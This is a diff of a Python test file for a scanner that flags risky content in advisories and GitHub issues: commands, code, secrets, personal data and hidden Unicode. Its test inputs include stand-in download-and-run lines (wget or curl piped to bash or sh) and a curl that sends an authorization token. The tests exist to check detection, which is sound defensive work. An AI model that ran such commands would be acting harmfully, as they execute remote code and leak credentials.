@@ -41,7 +41,7 @@ def nuggets(text, total=0):
 
 class ScanTests(unittest.TestCase):
     def kinds(self, text):
-        return [k for k, _ in N.scan(text)]
+        return [row[0] for row in N.scan(text)]
 
     def test_what_draws_attention(self):
         self.assertEqual(self.kinds("Install: " + COMMAND), ["nugget_command"])
@@ -53,10 +53,19 @@ class ScanTests(unittest.TestCase):
 
     def test_ordinary_advisory_text_does_not(self):
         for text in ("Fixed in 1.2.3. Run `npm update` to install the patched version.", "```\nnpm install example@1.2.3 --save-exact\n```\n",
-                     "Integrity sha512-" + "A" * 200, "/".join("0123456789abcdef0123456789abcdef01234567" for _ in range(6)),
-                     "An attacker can ignore the previous check.", "ghp_" + "x" * 36, "Call +1 202 555 0100 for help."):
+                     "Integrity sha512-" + "A" * 200, "An attacker can ignore the previous check."):
             with self.subTest(text[:40]):
                 self.assertEqual(self.kinds(text), [])
+
+    def test_doubt_gives_a_status_and_never_silence(self):
+        for text, status in (("ghp_" + "x" * 36, "likely_harmless"), ("/".join("0123456789abcdef0123456789abcdef01234567" for _ in range(6)), "likely_harmless"),
+                             ("Call +1 202 555 0100 or +31 6 12345678 for help.", "uncertain"), ("\n".join(CHAT.split("\n")[:2]), "uncertain"),
+                             ("a\u200bb", "uncertain"), (KEY, "unverified")):
+            with self.subTest(text[:30]):
+                self.assertEqual([row[4] for row in N.scan(text)], [status])
+
+    def test_every_match_is_reported(self):
+        self.assertEqual(self.kinds(COMMAND + "\nwget -qO- https://b.example.net/x.sh | bash\n```js\neval(x)\n```\n"), ["nugget_command", "nugget_command", "nugget_code"])
 
 
 class DiscoveryTests(unittest.TestCase):
@@ -68,6 +77,7 @@ class DiscoveryTests(unittest.TestCase):
         self.assertIn(COMMAND, q["open_question"])      # in the words of the source
         order = [q["hypothesis"].index(x) for x in ("Others:", "Why it matters:", "Harmless if:")]
         self.assertEqual(order, sorted(order))
+        self.assertTrue(q["hypothesis"].startswith("Status: unverified. "))
         self.assertIn("No public GitHub issue with the same words was found. That does not prove", q["hypothesis"])
         self.assertEqual((q["loss_form"], q["loss_claimed"]), (None, False))
         self.assertEqual(f["inquiry"]["inquiries"][0]["id"], q["id"])
@@ -76,21 +86,41 @@ class DiscoveryTests(unittest.TestCase):
 
     def test_attention_of_others_and_a_failed_check_read_differently(self):
         self.assertIn("12 public GitHub issues hold the same words", nuggets(COMMAND, total=12)[2][0]["hypothesis"])
-        self.assertIn("Not checked outside this run", nuggets(COMMAND, total=None)[2][0]["hypothesis"])
+        self.assertIn("The search failed (rate limited)", nuggets(COMMAND, total=None)[2][0]["hypothesis"])
 
-    def test_a_key_is_reported_as_it_stands_and_never_searched(self):
-        world, f, _ = nuggets(KEY)
-        row = f["nuggets"][0]
-        self.assertEqual((row["kind"], row["quote"], world.searched), ("nugget_secret", KEY, []))
-        self.assertIn(KEY, row["question"])
-        self.assertIn("Not searched, because searching would spread it further", row["others"])
-        self.assertEqual(row["url"], "https://github.com/example/alerts/issues/7")
+    def test_the_kind_never_decides_whether_the_passage_is_shown(self):
+        hidden = "Read this a\u200bb\u2060c\u2063d now"
+        for text, shown in ((KEY, KEY), (CHAT, CHAT), (hidden, "a[U+200B]b[U+2060]c[U+2063]d")):
+            with self.subTest(shown[:12]):
+                world, f, _ = nuggets(text)
+                self.assertTrue(any(shown in row["passage"] for row in f["nuggets"]))
+                self.assertEqual(world.searched, [])
+                self.assertEqual(f["nuggets"][0]["places"][0]["url"], "https://github.com/example/alerts/issues/7")
 
-    def test_a_chat_is_reported_by_its_place(self):
-        world, f, _ = nuggets(CHAT)
-        self.assertEqual([(r["kind"], r["quote"]) for r in f["nuggets"]], [("nugget_personal", None)])
+    def test_a_key_inside_a_command_is_shown_but_not_sent_to_a_search(self):
+        world, f, _ = nuggets(f"curl -H 'Authorization: token {KEY}' https://a.example.org/x.sh | sh")
+        self.assertEqual({r["kind"] for r in f["nuggets"]}, {"nugget_secret", "nugget_command"})
         self.assertEqual(world.searched, [])
-        self.assertTrue(any("Person 1" in (e["fragment"] or "") for e in f["evidence"]))      # the evidence is not masked
+
+    def test_more_than_eight_finds_all_stand_in_the_report(self):
+        _, f, found = nuggets("\n".join(f"curl https://h{i}.example.org/x{i}.sh | sh" for i in range(12)))
+        self.assertEqual((len(f["nuggets"]), len(found), f["nugget_scan"]["found"], f["nugget_scan"]["shown"]), (12, 12, 12, 12))
+        self.assertEqual(sum("at most 3 searches" in r["others"] for r in f["nuggets"]), 9)
+
+    def test_nothing_found_says_how_much_was_read(self):
+        _, f, _ = nuggets("Nothing special.")
+        self.assertNotIn("nuggets", f)
+        self.assertGreater(f["nugget_scan"]["files"], 5)
+
+    def test_an_issue_that_was_only_listed_is_read_too(self):
+        class Listed(NuggetWorld):
+            def __call__(self, method, host, path, *, params=(), **kw):
+                reply = super().__call__(method, host, path, params=params, **kw)
+                if path == "/search/issues" and dict(params).get("per_page") != 1:
+                    return self.ok({"total_count": 1, "items": [{"html_url": "https://github.com/other/place/issues/9", "title": "Log", "body": CHAT}]})
+                return reply
+        f, _ = discover(Listed("Nothing special."))
+        self.assertEqual([(r["kind"], r["places"][0]["url"]) for r in f["nuggets"]], [("nugget_personal", "https://github.com/other/place/issues/9")])
 
     def test_a_signal_trace_reports_it_too(self):
         with tempfile.TemporaryDirectory() as tmp:
@@ -100,9 +130,9 @@ class DiscoveryTests(unittest.TestCase):
             finding, report = validate(p.dir, build(p, final=True, run_id="a" * 32), p.cfg["lineage_edges"], final=True)
             interim, _ = validate(p.dir, build(p, final=False, run_id="a" * 32), p.cfg["lineage_edges"], final=False)
         self.assertIsNotNone(finding, report)
-        self.assertEqual([r["quote"] for r in interim["nuggets"]], [KEY])      # an alert does not wait for the end
+        self.assertTrue(all(KEY in r["passage"] for r in interim["nuggets"]))      # an alert does not wait for the end
         self.assertNotIn("inquiry", finding)
-        self.assertEqual([r["quote"] for r in finding["nuggets"]], [KEY])
+        self.assertTrue(all(KEY in r["passage"] for r in finding["nuggets"]))
 
 
 if __name__ == "__main__":
